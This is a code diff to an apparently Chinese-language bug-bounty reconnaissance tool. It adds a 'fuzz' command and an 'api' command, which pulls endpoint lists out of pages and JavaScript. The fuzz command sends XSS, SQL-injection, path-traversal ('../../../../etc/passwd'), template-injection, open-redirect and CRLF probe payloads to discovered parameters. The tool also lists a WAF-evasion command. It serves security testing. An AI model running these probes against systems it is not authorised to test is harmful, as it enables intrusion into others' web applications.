@@ -22,6 +22,8 @@
   bb evade  <url> [-p 参数 -v 载荷] [--auto]  载荷变形 + 组合收敛，实测哪种写法没被拦
   bb vhost  <url> -d 域名 [-w 字典]  虚拟主机枚举（Host 头）
   bb param  <url> [-w 字典]      隐藏参数发现（加参看响应差异）
+  bb fuzz   <url> [--params a,b]  参数 × 六类探针一把梭（sqli/xss/traversal/ssti/redirect/crlf）
+  bb api    <url|js> [--save]     从页面与 JS 里抽接口清单（axios/fetch/$.ajax/路径字面量）
   bb passive <domain>           被动子域：crt.sh/certspotter/otx/urlscan/rapiddns/hackertarget
   bb sourcemap <js-url> [--save 目录]  拉 sourcemap 并还原前端源码
   bb help
@@ -1421,14 +1423,12 @@ PARAM_WORDS = ("id uid user userid username name account email phone mobile toke
                "json callback jsonp pretty indent wsdl data body content text message msg title").split()
 
 
-def cmd_param(args):
-    vals = [a for a in args[1:] if not a.startswith("-")]
-    if not vals:
-        die("用法: bb param <url> [-w 字典] [--max 200] [--save]")
-    url = vals[0] if "://" in vals[0] else "https://" + vals[0]
-    words = _load_words(opt(args, "-w"), PARAM_WORDS)
-    mx = int(opt(args, "--max", "200"))
-    words = words[:mx]
+SQL_SIG = ("sql syntax", "mysql_fetch", "ora-0", "postgresql", "sqlite error",
+           "unclosed quotation", "quoted string not properly terminated",
+           "microsoft ole db", "odbc sql server", "syntax error at or near", "pg_query")
+
+
+def _discover(url, words, threads=8):
     base = fetch(url)
     bst = base.get("status")
     bbody = base.get("body") or b""
@@ -1437,17 +1437,14 @@ def cmd_param(args):
 
     def one(name):
         canary = "%s%d" % (name, random.randint(1000, 9999))
-        u = EV.set_param(url, name, canary)
-        r = fetch(u, timeout=min(TIMEOUT, 10))
+        r = fetch(EV.set_param(url, name, canary), timeout=min(TIMEOUT, 10))
         if r.get("status") == 0:
             return None
         body = r.get("body") or b""
-        h = hashlib.md5(body).hexdigest()
-        if r.get("status") == bst and h == bh:
+        if r.get("status") == bst and hashlib.md5(body).hexdigest() == bh:
             return None
         if abs(len(body) - blen) < 24 and r.get("status") == bst:
             return None
-        # 再打一次换个值：只有“把值归一化后仍然不同”才算真的参数生效
         canary2 = "%s%d" % (name, random.randint(100000, 999999))
         r2 = fetch(EV.set_param(url, name, canary2), timeout=min(TIMEOUT, 10))
         b2 = r2.get("body") or b""
@@ -1458,16 +1455,187 @@ def cmd_param(args):
                 "diff": len(body) - blen, "title": title_of(text_of(r))}
 
     hits = []
-    with cf.ThreadPoolExecutor(max_workers=8) as ex:
+    with cf.ThreadPoolExecutor(max_workers=threads) as ex:
         for r in ex.map(one, words):
             if r:
                 hits.append(r)
     hits.sort(key=lambda x: -abs(x["diff"]))
+    return {"status": bst, "len": blen, "tested": len(words), "found": hits}
+
+
+def cmd_param(args):
+    vals = [a for a in args[1:] if not a.startswith("-")]
+    if not vals:
+        die("用法: bb param <url> [-w 字典] [--max 200]")
+    url = vals[0] if "://" in vals[0] else "https://" + vals[0]
+    words = _load_words(opt(args, "-w"), PARAM_WORDS)[: int(opt(args, "--max", "200"))]
+    d = _discover(url, words)
     if JSON_OUT:
-        return jout({"baseline": {"status": bst, "len": blen}, "tested": len(words), "found": hits})
-    for r in hits:
+        return jout({"baseline": {"status": d["status"], "len": d["len"]},
+                     "tested": d["tested"], "found": d["found"]})
+    for r in d["found"]:
         out("%-18s %-4s %-8d %+d  %s" % (r["param"], r["status"], r["len"], r["diff"], r["title"]))
-    out("试了 %d 个名字，有差异 %d 个（基线 %s/%d）" % (len(words), len(hits), bst, blen))
+    out("试了 %d 个名字，有差异 %d 个（基线 %s/%d）" % (d["tested"], len(d["found"]), d["status"], d["len"]))
+
+
+def _probe_param(url, param, method="GET"):
+    hits = []
+
+    def send(v):
+        return fetch(EV.set_param(url, param, v), timeout=min(TIMEOUT, 10))
+
+    marker = "m1n1sx"
+    r = send(marker + "<svg/onload=alert(1)>")
+    b = text_of(r)
+    if marker in b and ("<svg" in b or "onload" in b):
+        hits.append(("xss", "raw", r.get("status")))
+    r = send("'")
+    low = text_of(r).lower()
+    sig = next((s for s in SQL_SIG if s in low), None)
+    if sig:
+        hits.append(("sqli", "error:" + sig, r.get("status")))
+    t = send("1' AND '1'='1")
+    f = send("1' AND '1'='2")
+    if t.get("status") and f.get("status"):
+        if t.get("status") != f.get("status") or abs(len(t.get("body") or b"") - len(f.get("body") or b"")) > 60:
+            hits.append(("sqli", "boolean", t.get("status")))
+    r = send("../../../../etc/passwd")
+    if "root:x:0:0" in text_of(r):
+        hits.append(("traversal", "etc/passwd", r.get("status")))
+    r = send("{{7*7}}")
+    tb = text_of(r)
+    if "49" in tb and "{{7*7}}" not in tb:
+        hits.append(("ssti", "49", r.get("status")))
+    r = send("//minis-canary.example/x")
+    loc = ""
+    for k, v in (r.get("headers") or {}).items():
+        if k.lower() == "location":
+            loc = v
+    if "minis-canary" in loc:
+        hits.append(("redirect", "Location 反射", r.get("status")))
+    r = send("%0d%0aMinis-Inject: 1")
+    if any(k.lower() == "minis-inject" for k in (r.get("headers") or {})):
+        hits.append(("crlf", "header injected", r.get("status")))
+    return hits
+
+
+def _save(title, sev, conf, asset, evidence):
+    try:
+        import subprocess
+        subprocess.run(["minis-assets", "finding", "--title", title, "--sev", sev, "--conf", conf,
+                        "--asset", asset, "--evidence", evidence],
+                       stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=20)
+    except Exception:
+        pass
+
+
+def cmd_fuzz(args):
+    vals = [a for a in args[1:] if not a.startswith("-")]
+    if not vals:
+        die("用法: bb fuzz <url> [--params a,b,c] [-w 字典] [--max 30] [--save]")
+    url = vals[0] if "://" in vals[0] else "https://" + vals[0]
+    names = []
+    given = opt(args, "--params")
+    if given:
+        names = [x.strip() for x in given.split(",") if x.strip()]
+    else:
+        words = _load_words(opt(args, "-w"), PARAM_WORDS)[: int(opt(args, "--max", "30"))]
+        err("! 先做参数发现（%d 个候选）" % len(words))
+        d = _discover(url, words)
+        names = [x["param"] for x in d["found"]]
+        if not names:
+            return out("没发现可用参数；用 --params 指定已知参数再试")
+        err("! 发现 %d 个参数，开始探测" % len(names))
+
+    results = []
+
+    def one(name):
+        try:
+            hits = _probe_param(url, name)
+        except Exception:
+            hits = []
+        return {"param": name, "hits": hits}
+
+    with cf.ThreadPoolExecutor(max_workers=4) as ex:
+        for r in ex.map(one, names):
+            results.append(r)
+    total = sum(len(r["hits"]) for r in results)
+    if JSON_OUT:
+        return jout({"url": url, "params": names, "results": results})
+    for r in results:
+        if not r["hits"]:
+            continue
+        for cls, ev, st in r["hits"]:
+            out("%-16s %-10s %-6s %s" % (r["param"], cls, st, ev))
+    out("参数 %d 个，命中 %d 处" % (len(names), total))
+    if "--save" in args and total:
+        host = host_of(url)
+        for r in results:
+            for cls, ev, st in r["hits"]:
+                sev = "high" if cls in ("sqli", "traversal", "crlf") else "medium"
+                _save("%s 疑似（%s）" % (cls, r["param"]), sev, "suspected", host,
+                      "%s %s=%s -> %s" % (url, r["param"], ev, st))
+        out("已按 suspected 写入资产库（用 minis-verify 逐条证实）")
+
+
+# ---------------------------------------------------------------- 接口提取
+
+API_PATTERNS = [
+    (r'axios\.(get|post|put|delete|patch)\s*\(\s*["\']([^"\']{2,200})["\']', 2),
+    (r'fetch\s*\(\s*["\']([^"\']{2,200})["\']', 1),
+    (r'\$\.(get|post|ajax)\s*\(\s*["\']([^"\']{2,200})["\']', 2),
+    (r'\.(?:open|send)\s*\(\s*["\'](?:GET|POST|PUT|DELETE)["\']\s*,\s*["\']([^"\']{2,200})["\']', 1),
+    (r'["\']((?:/api|/v\d|/rest|/graphql|/admin|/internal|/service)[A-Za-z0-9_\-/\.]{1,120})["\']', 1),
+]
+
+
+def cmd_api(args):
+    vals = [a for a in args[1:] if not a.startswith("-")]
+    if not vals:
+        die("用法: bb api <url|js> [--max 20] [--save]")
+    target = vals[0]
+    if target.startswith("http") and re.search(r"\.js(\?|$)", target):
+        r = fetch(target)
+        content = text_of(r)
+        base = target
+    else:
+        base = target if "://" in target else "https://" + target
+        page = fetch(base)
+        html = text_of(page)
+        srcs = [urllib.parse.urljoin(base, s) for s in
+                re.findall(r'<script\b[^>]*src=["\']([^"\']+)', html, re.I)]
+        chunks = [html]
+        for s in srcs[: int(opt(args, "--max", "20"))]:
+            rr = fetch(s, timeout=min(TIMEOUT, 15))
+            if rr.get("body"):
+                chunks.append(text_of(rr))
+        content = "\n".join(chunks)
+    found = {}
+    for pat, gi in API_PATTERNS:
+        for m in re.finditer(pat, content):
+            if gi == 2:
+                method, path = m.group(1).upper(), m.group(2)
+            else:
+                method, path = "GET", m.group(1)
+            if not path.startswith(("/", "http")):
+                continue
+            u = path if path.startswith("http") else urllib.parse.urljoin(base, path)
+            found.setdefault(u, set()).add(method)
+    rows = [{"url": u, "methods": sorted(v)} for u, v in found.items()]
+    rows.sort(key=lambda x: x["url"])
+    if "--save" in args:
+        import subprocess
+        for r in rows[:200]:
+            try:
+                subprocess.run(["minis-assets", "add", r["url"], "-k", "url", "--source", "bb api"],
+                               stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=15)
+            except Exception:
+                pass
+    if JSON_OUT:
+        return jout({"base": base, "count": len(rows), "endpoints": rows})
+    for r in rows[:150]:
+        out("%-8s %s" % (",".join(r["methods"]), r["url"]))
+    out("接口 %d 个" % len(rows))
 
 
 # ---------------------------------------------------------------- 变形收敛
@@ -1740,7 +1908,7 @@ CMDS = {
     "cors": cmd_cors, "tls": cmd_tls, "takeover": cmd_takeover, "geo": cmd_geo, "digest": cmd_digest,
     "waf": cmd_waf, "swagger": cmd_swagger, "graphql": cmd_graphql, "asn": cmd_asn, "buckets": cmd_buckets,
     "evade": cmd_evade, "passive": cmd_passive, "sourcemap": cmd_sourcemap, "vhost": cmd_vhost,
-    "param": cmd_param,
+    "param": cmd_param, "fuzz": cmd_fuzz, "api": cmd_api,
 }
 
 
